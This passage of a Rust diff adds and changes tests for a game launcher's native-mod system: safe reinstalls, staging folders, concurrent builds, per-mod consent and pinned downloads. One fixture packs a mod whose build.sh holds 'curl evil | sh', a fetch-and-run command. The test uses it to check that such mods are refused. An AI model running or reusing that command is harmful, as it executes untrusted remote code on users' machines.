+    /// The same for an imported build (`build_import`), which copies its base too.
+    #[test]
+    fn a_reinstall_of_the_base_waits_for_an_import_copying_it() {
+        if !in_own_home(
+            "native_mods::tests::a_reinstall_of_the_base_waits_for_an_import_copying_it",
+        ) {
+            return;
+        }
+        let base = "v2026.12.05";
+        reinstall_waits_for(base, move || {
+            let versions = backend::version_dir(base).parent().unwrap().to_path_buf();
+            let tag =
+                crate::build_import::install_in(&versions, base, b"game", "game", "2026-12-07")?;
+            Ok(carried(&versions.join(tag), Target::Client))
+        });
+    }
+
+    /// A reinstall whose new folder can't be moved in leaves the old one whole and complete, and a
+    /// build waiting at the version lock meanwhile copies it.
+    #[test]
+    fn a_reinstall_that_cant_move_in_keeps_the_old_version() {
+        if !in_own_home("native_mods::tests::a_reinstall_that_cant_move_in_keeps_the_old_version") {
+            return;
+        }
+        let base = "v2026.12.04";
+        install_release(base, "first").unwrap();
+        let (moving, paused) = std::sync::mpsc::channel();
+        let (resume, resumed) = std::sync::mpsc::channel::<()>();
+        let reinstall = std::thread::spawn(move || {
+            on_step(move |step| match step {
+                "rename" => {
+                    moving.send(()).unwrap();
+                    resumed.recv().unwrap();
+                    Err("could not move in".into())
+                }
+                _ => Ok(()),
+            });
+            install_release(base, "second")
+        });
+        paused.recv().unwrap();
+        let binary = dir("move-in").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let (waiting, at_lock) = std::sync::mpsc::channel();
+        let native = "native-move-in";
+        let build = std::thread::spawn(move || {
+            on_step(move |step| {
+                if step == "lock" {
+                    let _ = waiting.send(());
+                }
+                Ok(())
+            });
+            let about =
+                serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "server"});
+            install(base, native, Target::Server, &binary, &[], &about, &[])
+        });
+        at_lock.recv().unwrap();
+        resume.send(()).unwrap();
+        assert_eq!(reinstall.join().unwrap(), Err("could not move in".into()));
+        build.join().unwrap().unwrap();
+        let installed = backend::version_dir(base);
+        assert!(installed.join(backend::COMPLETE).is_file());
+        for file in carried(&installed, Target::Client) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+        for file in carried(&Target::Server.directory(native), Target::Server) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+    }
+
+    /// A reinstall that can neither move its new folder in nor put the old one back keeps the old
+    /// version whole in its staging folder, and the error names it.
+    #[test]
+    fn a_reinstall_that_fails_to_publish_restores_the_old_version() {
+        if !in_own_home(
+            "native_mods::tests::a_reinstall_that_fails_to_publish_restores_the_old_version",
+        ) {
+            return;
+        }
+        let tag = "v2026.12.10";
+        install_release(tag, "first").unwrap();
+        on_step(|step| {
+            if step == "publish" {
+                return Err("publish failed".into());
+            }
+            Ok(())
+        });
+        let error = install_release(tag, "second").unwrap_err();
+        on_step(|_| Ok(()));
+        assert!(error.contains("publish failed"), "{error}");
+        assert!(
+            backend::is_installed(tag),
+            "the old version is installed again"
+        );
+        let target = backend::version_dir(tag);
+        for name in FILES {
+            assert_eq!(
+                fs::read_to_string(target.join(name)).unwrap(),
+                "first",
+                "{name}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_reinstall_that_cant_put_the_old_version_back_keeps_it() {
+        if !in_own_home(
+            "native_mods::tests::a_reinstall_that_cant_put_the_old_version_back_keeps_it",
+        ) {
+            return;
+        }
+        let tag = "v2026.12.08";
+        install_release(tag, "first").unwrap();
+        let target = backend::version_dir(tag);
+        let in_the_way = target.join("in the way");
+        on_step(move |step| {
+            if step == "rename" {
+                // In the way of the new folder and of the old one's way back.
+                fs::create_dir_all(&in_the_way).unwrap();
+            }
+            Ok(())
+        });
+        let error = install_release(tag, "second").unwrap_err();
+        on_step(|_| Ok(()));
+        let root = target.parent().unwrap();
+        let kept = fs::read_dir(root)
+            .unwrap()
+            .flatten()
+            .map(|e| e.path().join("replaced"))
+            .find(|kept| kept.is_dir())
+            .expect("the old version is kept");
+        assert!(error.contains(&kept.display().to_string()), "{error}");
+        for name in FILES {
+            assert_eq!(
+                fs::read_to_string(kept.join(name)).unwrap(),
+                "first",
+                "{name}"
+            );
+        }
+    }
+
+    /// An old version a killed install moved aside (and never put back) stays through the next
+    /// install's sweep, and goes once the tag is installed again.
+    #[test]
+    fn a_sweep_keeps_an_old_version_a_killed_install_moved_aside() {
+        if !in_own_home(
+            "native_mods::tests::a_sweep_keeps_an_old_version_a_killed_install_moved_aside",
+        ) {
+            return;
+        }
+        let tag = "v2026.12.09";
+        install_release(tag, "first").unwrap();
+        let target = backend::version_dir(tag);
+        let killed = target
+            .parent()
+            .unwrap()
+            .join(format!(".{tag}.partial-killed"));
+        fs::create_dir_all(&killed).unwrap();
+        fs::write(killed.join(".lock"), b"").unwrap();
+        fs::rename(&target, killed.join("replaced")).unwrap();
+        install_release(tag, "second").unwrap();
+        let kept = killed.join("replaced/horizon-ctl");
+        assert_eq!(fs::read_to_string(kept).unwrap(), "first");
+        install_release(tag, "third").unwrap();
+        assert!(
+            !killed.exists(),
+            "it stays after the tag is installed again"
+        );
+    }
+
+    /// An install stages in a folder made new, never in one that is there already: another
+    /// install's folder, under the name every install once shared or under its own name with its
+    /// lock held, is left as it is. A killed install's folder (its lock free) is removed.
+    #[test]
+    fn an_install_never_stages_in_a_folder_already_there() {
+        if !in_own_home("native_mods::tests::an_install_never_stages_in_a_folder_already_there") {
+            return;
+        }
+        let tag = "v2026.12.03";
+        let root = backend::version_dir(tag).parent().unwrap().to_path_buf();
+        let [shared, live, killed] =
+            ["", "-live", "-killed"].map(|end| root.join(format!(".{tag}.partial{end}")));
+        for folder in [&shared, &live, &killed] {
+            fs::create_dir_all(folder).unwrap();
+            fs::write(folder.join("download"), b"another install's").unwrap();
+            fs::write(folder.join(".lock"), b"").unwrap();
+        }
+        let held = fs::File::open(live.join(".lock")).unwrap();
+        held.lock().unwrap();
+        install_release(tag, "first").unwrap();
+        drop(held);
+        assert_eq!(
+            fs::read_to_string(backend::version_dir(tag).join("horizon-ctl")).unwrap(),
+            "first"
+        );
+        for kept in [&shared, &live] {
+            assert_eq!(
+                fs::read(kept.join("download")).unwrap(),
+                b"another install's"
+            );
+        }
+        assert!(!killed.exists(), "a killed install's folder stays");
+    }
+
+    /// Two builds of one version each stage in a folder of their own: a build paused in its copy
+    /// while another build of the version runs whole still installs.
+    #[test]
+    fn two_builds_of_a_version_each_stage_their_own() {
+        if !in_own_home("native_mods::tests::two_builds_of_a_version_each_stage_their_own") {
+            return;
+        }
+        let base = "v2026.12.06";
+        install_release(base, "first").unwrap();
+        let binary = dir("two-builds").join("built");
+        fs::write(&binary, b"native game").unwrap();
+        let native = "native-two-builds";
+        let build = move || {
+            let about =
+                serde_json::json!({"base": base, "horizon": "0".repeat(40), "target": "server"});
+            install(base, native, Target::Server, &binary, &[], &about, &[])
+        };
+        let (copying, paused) = std::sync::mpsc::channel();
+        let (resume, resumed) = std::sync::mpsc::channel::<()>();
+        let first = std::thread::spawn({
+            let build = build.clone();
+            move || {
+                let mut once = true;
+                on_step(move |step| {
+                    if step == "copied" && std::mem::take(&mut once) {
+                        copying.send(()).unwrap();
+                        resumed.recv().unwrap();
+                    }
+                    Ok(())
+                });
+                build()
+            }
+        });
+        paused.recv().unwrap();
+        build().unwrap();
+        resume.send(()).unwrap();
+        first.join().unwrap().unwrap();
+        for file in carried(&Target::Server.directory(native), Target::Server) {
+            assert_eq!(
+                fs::read_to_string(&file).unwrap(),
+                "first",
+                "{}",
+                file.display()
+            );
+        }
+    }
+
+    /// Two installs of one tag each unpack the download they checked: the first is paused once its
+    /// download is checked, the second downloads other files meanwhile, and the first still
+    /// installs its own files, then the second its own.
+    #[test]
+    fn two_installs_of_a_tag_each_unpack_their_own_download() {
+        if !in_own_home("native_mods::tests::two_installs_of_a_tag_each_unpack_their_own_download")
+        {
+            return;
+        }
+        let tag = "v2026.12.02";
+        let paused_install = |install: &'static str| {
+            let (checked, paused) = std::sync::mpsc::channel();
+            let (resume, resumed) = std::sync::mpsc::channel::<()>();
+            let installing = std::thread::spawn(move || {
+                on_step(move |step| {
+                    if step == "downloaded" {
+                        checked.send(()).unwrap();
+                        resumed.recv().unwrap();
+                    }
+                    Ok(())
+                });
+                install_release(tag, install)
+            });
+            paused.recv().unwrap();
+            (resume, installing)
+        };
+        let (resume_first, first) = paused_install("first");
+        let (resume_second, second) = paused_install("second");
+        resume_first.send(()).unwrap();
+        first.join().unwrap().unwrap();
+        let installed = backend::version_dir(tag);
+        assert_eq!(
+            fs::read_to_string(installed.join("horizon-ctl")).unwrap(),
+            "first"
+        );
+        resume_second.send(()).unwrap();
+        second.join().unwrap().unwrap();
+        assert_eq!(
+            fs::read_to_string(installed.join("horizon-ctl")).unwrap(),
+            "second"
+        );
+    }
+
     /// The player's route, from a fresh data folder with nothing registered by hand: the
     /// launcher's own install of a release, a native build on it, then an update to a newer
     /// release and a switch to it. The native build reads its base's resources throughout.
@@ -3180,10 +4108,7 @@ mod tests {
                 .collect();
         let install_release = |tag: &str| {
             let listener = TcpListener::bind("127.0.0.1:0").unwrap();
-            let url = format!(
-                "http://{}/horizon-linux-x86_64.tar.gz",
-                listener.local_addr().unwrap()
-            );
+            let listener_addr = listener.local_addr().unwrap();
             let body = archive.clone();
             let server = std::thread::spawn(move || {
                 let (mut stream, _) = listener.accept().unwrap();
@@ -3197,17 +4122,14 @@ mod tests {
                 .unwrap();
                 stream.write_all(&body).unwrap();
             });
-            let release = backend::Release {
+            let pinned = backend::Pinned {
+                bases: vec![format!("http://{}/{{tag}}/{{file}}", listener_addr)],
                 tag: tag.into(),
-                name: tag.into(),
-                body: String::new(),
-                date: String::new(),
-                time: String::new(),
-                asset: Some((url, archive.len() as u64)),
-                prerelease: false,
-                nightly: None,
+                name: "horizon-linux-x86_64.tar.gz".into(),
+                sha256: sha256.clone(),
+                size: Some(archive.len() as u64),
             };
-            backend::install_as(&release, tag, &sha256, None, |_| {}).unwrap();
+            backend::install_as(tag, &pinned, None, |_| {}).unwrap();
             server.join().unwrap();
             // `horizon-launcher prepare` writes the resources from the player's own Minecraft.
             let resources = backend::resources(tag);
@@ -3271,6 +4193,7 @@ mod tests {
                         }],
                         error: "compiler failure".into(),
                         compiling: true,
+                        grouped: false,
                     });
                 }
                 assert_eq!(skip[0].id, "broken");
@@ -3302,6 +4225,7 @@ mod tests {
                     }],
                     error: "compiler failure".into(),
                     compiling: true,
+                    grouped: false,
                 })
             },
             &|_| {},
@@ -3309,6 +4233,100 @@ mod tests {
         let error = String::from(result.unwrap_err());
         assert!(error.contains("broken"), "{error}");
         assert!(error.ends_with("compiler failure"), "{error}");
+    }
+
+    /// #24310: when every native mod doesn't fit and the player builds
+    /// without them, the retry builds the stock game with them left out
+    /// instead of dead-ending: `pipeline` no longer answers
+    /// `Failed::Nothing` when mods were left out, so `isolated` returns
+    /// the build with the left-out mods recorded on it.
+    #[test]
+    fn building_without_the_unfit_mods_builds_the_stock_game() {
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-skip-all";
+        let resources = backend::resources(base);
+        fs::create_dir_all(&resources).unwrap();
+        fs::write(resources.join("horizon-resources.json"), "{}").unwrap();
+        let game = backend::version_dir(base);
+        fs::write(game.join(".installed"), "").unwrap();
+        fs::write(
+            game.join("developer.json"),
+            serde_json::json!({"revision": A}).to_string(),
+        )
+        .unwrap();
+        if cfg!(windows) {
+            fs::copy(std::env::current_exe().unwrap(), game.join(backend::CLIENT)).unwrap();
+        }
+        let folder = dir("skip-all-mods");
+        write_native(&folder.join("earshot"), "earshot", A, B);
+        let unfit = LeftOut {
+            id: "earshot".into(),
+            version: "0.3.0".into(),
+            why: isolate::Why::Unfit("earshot doesn't fit".into()),
+        };
+        let input = bundle_in(&folder.join("earshot")).unwrap().unwrap();
+        let platform = platform_for_game(base).unwrap();
+        let key = format!("{}:{base}", platform.cache_key().unwrap_or_default());
+        let version = version_for(
+            A,
+            MIXINS_REV,
+            Profile::Optimized,
+            Target::Client,
+            Some(&key),
+            None,
+            std::slice::from_ref(&input),
+        )
+        .unwrap();
+        let out = backend::version_dir(&version);
+        fs::create_dir_all(&out).unwrap();
+        fs::write(out.join(".installed"), "").unwrap();
+        fs::write(out.join(backend::CLIENT), "stock game").unwrap();
+        fs::write(
+            out.join("native-mods.json"),
+            serde_json::json!({
+                "base": base,
+                "horizon": A,
+                "target": "client",
+                "left_out": [unfit.to_json()],
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let mut calls = 0;
+        let result = isolated(
+            |skip| {
+                calls += 1;
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![unfit.clone()],
+                        error: "earshot doesn't fit".into(),
+                        compiling: false,
+                        grouped: false,
+                    });
+                }
+                pipeline(
+                    &lease,
+                    base,
+                    &folder,
+                    Profile::Optimized,
+                    Target::Client,
+                    BuildOptions {
+                        check_consent: false,
+                        skip,
+                        ..BuildOptions::default()
+                    },
+                    &|_| {},
+                )
+            },
+            &|_| {},
+        );
+        let built = result.unwrap();
+        assert_eq!(built.version, version);
+        assert_eq!(built.left_out, [unfit]);
+        assert_eq!(calls, 2);
+        fs::remove_dir_all(folder).unwrap();
     }
 
     #[test]
@@ -3394,6 +4412,7 @@ mod tests {
         .unwrap();
         let verdict = fit::Verdict::NoList {
             made_for: pin,
+            why: None,
             age: fit::Age::Newer,
         };
         let stopped = guard_worlds(
@@ -3464,6 +4483,36 @@ mod tests {
         fs::remove_dir_all(home).unwrap();
     }
 
+    /// #24312: a grouped refusal is returned as-is when the retry then has
+    /// nothing left to build, without per-mod labels repeated above it.
+    #[test]
+    fn a_grouped_refusal_is_not_prefaced_with_per_mod_labels() {
+        let _guard = scratch_state();
+        let grouped = "2 mods aren't compatible with the Dec 13 update.\nEarshot and Greeter haven't been updated for this version. Details are in the build log.";
+        let result = isolated(
+            |skip| {
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![LeftOut {
+                            id: "earshot".into(),
+                            version: "1.0.0".into(),
+                            why: isolate::Why::Unfit("why".into()),
+                        }],
+                        error: grouped.to_string(),
+                        compiling: false,
+                        grouped: true,
+                    });
+                }
+                Err(Failed::Nothing)
+            },
+            &|_| {},
+        );
+        let Failed::Other(text) = result.unwrap_err() else {
+            panic!("the grouped refusal passes through alone");
+        };
+        assert_eq!(text, grouped);
+    }
+
     #[test]
     fn isolation_bounds_recompiles_and_keeps_the_failure() {
         let _guard = scratch_state();
@@ -3480,6 +4529,7 @@ mod tests {
                     }],
                     error: "compiler failure".into(),
                     compiling: true,
+                    grouped: false,
                 })
             },
             &|_| {},
@@ -3985,7 +5035,7 @@ mod tests {
             .collect();
         assert_eq!(enabled, ["veinminer"], "the old file asks for no build");
         clear_log().unwrap();
-        warn_legacy(&home);
+        warn_legacy(&home).unwrap();
         let log = fs::read_to_string(log_path()).unwrap();
         assert!(
             log.starts_with("warning: ") && log.contains("fps_counter.hmod"),
@@ -4014,6 +5064,46 @@ mod tests {
         let error = installed_mods(&home).unwrap_err();
         assert!(error.contains("No native mod is turned on"), "{error}");
         assert_eq!(fs::read(&legacy).unwrap(), bytes, "left as it was");
+        let _ = fs::remove_dir_all(home);
+    }
+
+    #[test]
+    fn a_missing_installed_mods_folder_reads_as_no_mods() {
+        let _guard = scratch_state();
+        let home = dir("no-installed-folder-home");
+        // No `INSTALLED` folder at all: the normal case of a game with no native mods.
+        assert_eq!(installed_files(&home).unwrap(), Vec::<PathBuf>::new());
+        let error = installed_mods(&home).unwrap_err();
+        assert!(
+            error.contains("No native mod is turned on"),
+            "a missing folder is no mods, not a read error: {error}"
+        );
+        let _ = fs::remove_dir_all(home);
+    }
+
+    #[test]
+    fn an_unreadable_installed_mods_folder_stops_the_build_switch() {
+        let _guard = scratch_state();
+        let home = dir("installed-folder-is-a-file-home");
+        // A plain file where the installed-mods folder should be: the folder can't be read.
+        let folder = home.join(INSTALLED);
+        fs::write(&folder, b"not a folder").unwrap();
+        let error = installed_files(&home).unwrap_err();
+        assert!(
+            error.contains(&folder.display().to_string()),
+            "the error names the folder: {error}"
+        );
+        // Staging stops with that error, not with the no-mods message a damaged folder
+        // used to produce by reading as an empty list.
+        let error = installed_mods(&home).unwrap_err();
+        assert!(
+            error.contains(&folder.display().to_string()),
+            "the build stops on the read error: {error}"
+        );
+        assert!(
+            !error.contains("No native mod is turned on"),
+            "not mistaken for no mods: {error}"
+        );
         let _ = fs::remove_dir_all(home);
     }
 
@@ -4095,6 +5185,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             None,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -4107,44 +5198,68 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
+        // A republished SDK index (same revision, new SHA) is another build;
+        // the same index is the same build.
+        let with = |sha: &str| {
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                Some(sha),
+                &bundles(&out).unwrap(),
+            )
+            .unwrap()
+        };
+        assert_ne!(with("index-a"), with("index-b"));
+        assert_eq!(with("index-a"), with("index-a"));
         pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
 
-    /// A player's report (11-04): Right-Click Crops 1.0.0 pins Nightly 2026-10-31's commit, so
-    /// The commit-date cache (`dates.json`) is asked once per revision and kept for later
-    /// builds.
+    /// A source (and its commit date) is used only when the releases list pins it.
     #[test]
-    fn a_commit_date_is_asked_once_and_kept() {
-        let d = dir("commit-dates");
-        let file = d.join(DATES);
-        let ask = |_: &str, r: &str| -> Result<String, String> { Ok(format!("date of {r}")) };
+    fn a_source_no_list_pins_is_refused() {
+        let keys = crate::dist::tests::Keys::new();
+        let snapshot = keys.snapshot_of(serde_json::json!({
+            "tags": [], "bases": ["https://dl.example/{tag}/{file}"],
+            "objects": {format!("horizon-mixins@{A}"):
+                {"sha256": "1".repeat(64), "size": 5, "date": "2026-12-01T00:00:00Z"}}
+        }));
+        let pinned = pinned_object(&snapshot, &format!("horizon-mixins@{A}")).unwrap();
         assert_eq!(
-            remembered(&file, "acme/x", A, ask).unwrap(),
-            format!("date of {A}")
+            (pinned.size, pinned.date.as_str()),
+            (5, "2026-12-01T00:00:00Z")
         );
-        let offline = |_: &str, _: &str| -> Result<String, String> { Err("offline".into()) };
-        assert_eq!(
-            remembered(&file, "acme/x", A, offline).unwrap(),
-            format!("date of {A}")
-        );
-        // Another repo or revision isn't known yet.
-        assert!(remembered(&file, "acme/y", A, offline).is_err());
-        assert!(remembered(&file, "acme/x", B, offline).is_err());
-        // A broken file is asked again and rewritten.
-        fs::write(&file, "not json").unwrap();
-        assert_eq!(
-            remembered(&file, "acme/x", B, ask).unwrap(),
-            format!("date of {B}")
-        );
-        assert_eq!(
-            remembered(&file, "acme/x", B, offline).unwrap(),
-            format!("date of {B}")
-        );
+        assert!(pinned_object(&snapshot, &format!("horizon-mixins@{B}")).is_err());
+        assert!(pinned_object(&snapshot, &format!("horizon@{A}")).is_err());
+    }
+
+    /// One operation reads one snapshot from start to end, an operation inside it the same one;
+    /// outside an operation the records are read each time.
+    #[test]
+    fn one_native_operation_reads_one_snapshot() {
+        let keys = crate::dist::tests::Keys::new();
+        {
+            let _build = Operation::with(Ok(keys.snapshot(serde_json::json!([]))));
+            let taken = lists();
+            assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
+            {
+                let _inner = Operation::with(Err("another read".into()));
+                assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
+            }
+            assert!(std::rc::Rc::ptr_eq(&taken, &lists()));
+            // Under an outer operation (a build holding its lease), a start fetches nothing.
+            let _under_lease = Operation::starting(|| panic!("refreshed under the lease"));
+            assert!(listed(|s| Ok(s.roles.epoch)).is_ok());
+        }
+        assert!(!std::rc::Rc::ptr_eq(&lists(), &lists()));
     }
 
     #[test]
@@ -4179,6 +5294,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
@@ -4210,6 +5326,40 @@ mod tests {
     }
 
     #[test]
+    fn native_library_features_change_the_installed_version() {
+        let scratch = tempfile::tempdir().unwrap();
+        let physics = scratch.path().join("physics");
+        let consumer = scratch.path().join("consumer");
+        write_bundle(&physics, "physics", "");
+        write_bundle(&consumer, "consumer", "");
+        let library_cargo = physics.join("Cargo.toml");
+        let cargo = fs::read_to_string(&library_cargo).unwrap();
+        fs::write(&library_cargo, format!("{cargo}\n[features]\nsimd=[]\n")).unwrap();
+        let manifest = consumer.join(NATIVE_MANIFEST);
+        let base = fs::read_to_string(&manifest).unwrap();
+        let version = |spec| {
+            fs::write(
+                &manifest,
+                format!("{base}\n[dependencies]\nphysics={spec}\n"),
+            )
+            .unwrap();
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                None,
+                &bundles(scratch.path()).unwrap(),
+            )
+            .unwrap()
+        };
+        let defaults = version("'*'");
+        assert_ne!(defaults, version("{version='*', features=['simd']}"));
+        assert_ne!(defaults, version("{version='*', default-features=false}"));
+    }
+
+    #[test]
     fn cached_mixin_output_isolated_from_next_build() {
         let d = dir("injection-cache-stage");
         let fresh = d.join("fresh");
@@ -4237,6 +5387,103 @@ mod tests {
         );
         assert!(!stage.join("stale.rs").exists());
         fs::remove_dir_all(d).unwrap();
+    }
+
+    #[test]
+    fn an_unchanged_installed_build_needs_no_tools_but_still_checks_consent() {
+        if !in_own_home(
+            "native_mods::tests::an_unchanged_installed_build_needs_no_tools_but_still_checks_consent",
+        ) {
+            return;
+        }
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-reuse";
+        let resources = backend::resources(base);
+        fs::create_dir_all(&resources).unwrap();
+        fs::write(resources.join("horizon-resources.json"), "{}").unwrap();
+        let game = backend::version_dir(base);
+        fs::write(game.join(".installed"), "").unwrap();
+        fs::write(
+            game.join("developer.json"),
+            serde_json::json!({"revision": A}).to_string(),
+        )
+        .unwrap();
+        if cfg!(windows) {
+            fs::copy(std::env::current_exe().unwrap(), game.join(backend::CLIENT)).unwrap();
+        }
+        let instance = instances::selected();
+        let source = dir("reuse-source");
+        write_native(&source, "helper", A, B);
+        fs::write(
+            source.join("Cargo.toml"),
+            "[package]\nname='helper'\nversion='0.3.0'\n[dependencies]\nhorizon-mod-api={path='.horizon/sdk/api/crates/horizon-mod-api'}\n",
+        )
+        .unwrap();
+        fs::create_dir_all(instance.home.join(INSTALLED)).unwrap();
+        install_hmod(&source, &instance.home, "helper", "");
+        crate::browser::java::set_enabled(&instance.home, "helper", true).unwrap();
+        let input = bundle_in(&source).unwrap().unwrap();
+        let platform = platform_for_game(base).unwrap();
+        let key = format!("{}:{base}", platform.cache_key().unwrap_or_default());
+        let version = version_for(
+            A,
+            B,
+            Profile::Optimized,
+            Target::Client,
+            Some(&key),
+            None,
+            std::slice::from_ref(&input),
+        )
+        .unwrap();
+        let out = backend::version_dir(&version);
+        fs::create_dir_all(&out).unwrap();
+        fs::write(out.join(".installed"), "").unwrap();
+        fs::write(out.join(backend::CLIENT), "kept game").unwrap();
+        fs::write(
+            out.join("native-mods.json"),
+            serde_json::json!({"base":base,"horizon":A,"target":"client","left_out":[]})
+                .to_string(),
+        )
+        .unwrap();
+        let mut settings = backend::Settings::load();
+        settings.native_consents_migrated = true;
+        settings.allow_native_mods().unwrap();
+        settings
+            .record_native_mod_consents(&[("helper".into(), source_digest(&input).unwrap())])
+            .unwrap();
+        let run = || {
+            build_installed(
+                base,
+                &instance,
+                None,
+                Asked {
+                    caller: Caller::Window,
+                    back_up: false,
+                    diagnostics: Diagnostics::default(),
+                },
+                |_| {},
+                |_| false,
+            )
+        };
+        assert_eq!(run().unwrap(), version);
+        let log = fs::read_to_string(log_path()).unwrap();
+        for step in ["native.stage", "native.snapshot", "native.reuse"] {
+            let line = trf("{step}: {ms} ms", &[("step", step), ("ms", "<ms>")]);
+            let (prefix, suffix) = line.split_once("<ms>").unwrap();
+            assert!(
+                log.lines().any(|line| {
+                    line.strip_prefix(prefix)
+                        .and_then(|s| s.strip_suffix(suffix))
+                        .is_some_and(|ms| ms.parse::<f64>().is_ok())
+                }),
+                "{log}"
+            );
+        }
+        fs::write(source.join("src/lib.rs"), "pub fn changed() {}").unwrap();
+        install_hmod(&source, &instance.home, "helper", "");
+        assert!(matches!(run(), Err(Failed::Unconsented(ids)) if ids == ["helper"]));
+        fs::remove_dir_all(source).unwrap();
     }
 
     #[test]
@@ -4581,7 +5828,7 @@ mod tests {
             &folder,
             &output,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -4595,7 +5842,7 @@ mod tests {
             &folder,
             &managed,
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -4633,6 +5880,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -4699,7 +5947,7 @@ mod tests {
             &folder,
             &output,
             Some(profile),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         ));
@@ -4712,6 +5960,7 @@ mod tests {
                 Asked {
                     caller: Caller::CommandLine,
                     back_up: false,
+                    diagnostics: Diagnostics::default(),
                 },
                 |_| {},
                 |_| false,
@@ -4750,6 +5999,43 @@ mod tests {
         original.save().unwrap();
     }
 
+    /// Per-mod consent: the global permission alone does not consent to a native mod as it
+    /// now stands. A new mod is refused by name; consent recorded for its exact files lets
+    /// it through silently; changed files are refused by name again.
+    #[test]
+    fn per_mod_consent_names_a_new_or_changed_native_mod() {
+        let _guard = scratch_state();
+        let original = backend::Settings::load();
+        let mut cleared = backend::Settings::load();
+        cleared.native_mod_consents.remove("hello");
+        cleared.native_consents_migrated = true;
+        cleared.allow_native_mods().unwrap();
+        let folder = dir("consent-per-mod");
+        write_bundle(&folder, "hello", "fn hook() {}");
+        let bundle = scan_bundles(&folder).unwrap().pop().unwrap();
+        let digest = source_digest(&bundle).expect("the bundle's files read");
+        let mods = vec![(bundle.manifest.id.clone(), Some(digest.clone()))];
+        // Only the legacy global grant stands: `hello` is refused, by name.
+        let refused = |mods: &[(String, Option<String>)]| {
+            let error = check_mod_consents(mods).unwrap_err();
+            assert!(
+                matches!(&error, Failed::Unconsented(ids) if ids == &["hello".to_string()]),
+                "{error:?}"
+            );
+            assert!(error.to_string().contains("hello"), "{error}");
+        };
+        refused(&mods);
+        // Consent to these exact files: the check passes silently.
+        backend::Settings::load()
+            .record_native_mod_consents(&[("hello".into(), digest)])
+            .unwrap();
+        check_mod_consents(&mods).unwrap();
+        // The same mod with changed files is a mod never consented to, again.
+        refused(&[("hello".to_string(), Some("0".repeat(64)))]);
+        original.save().unwrap();
+        let _ = fs::remove_dir_all(&folder);
+    }
+
     /// The build log ([`clear_log`], [`append_log`]): fresh for every attempt, and an early
     /// failure (before any command ran) recorded in it, in one test because they share the
     /// one log file.
@@ -4773,7 +6059,7 @@ mod tests {
             &folder,
             &out.join("server"),
             Some(Profile::Optimized),
-            false,
+            ServerExport::default(),
             |_| {},
             |_| false,
         )
@@ -4872,6 +6158,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -4912,6 +6199,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| steps.borrow_mut().push(step.label()),
             |_| false,
@@ -4971,6 +6259,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5051,6 +6340,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: waiting.snapshot.back_up,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Waiting) {
@@ -5121,6 +6411,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5158,6 +6449,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5200,6 +6492,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5245,7 +6538,7 @@ mod tests {
             &scratch,
             &output,
             None,
-            false,
+            ServerExport::default(),
             |step| {
                 if matches!(step, Step::Busy) {
                     let mut settings = backend::Settings::load();
@@ -5301,6 +6594,7 @@ mod tests {
             Asked {
                 caller: Caller::Window,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |step| {
                 if matches!(step, Step::Busy) {
@@ -5318,6 +6612,106 @@ mod tests {
             "{:?}",
             result.map_err(String::from)
         );
+    }
+
+    /// #16702: a build whose Cargo runs in the moved Cargo home holds that home for as long as its
+    /// lease and every share of it last, so another build folder's cleanup can't claim it; a build
+    /// whose build folder keeps its own Cargo home takes nothing outside its lease.
+    #[test]
+    fn a_build_holds_the_moved_cargo_home_for_as_long_as_its_lease() {
+        // The moved home is this process's one scratch folder: one test at a time uses it.
+        let _guard = scratch_state();
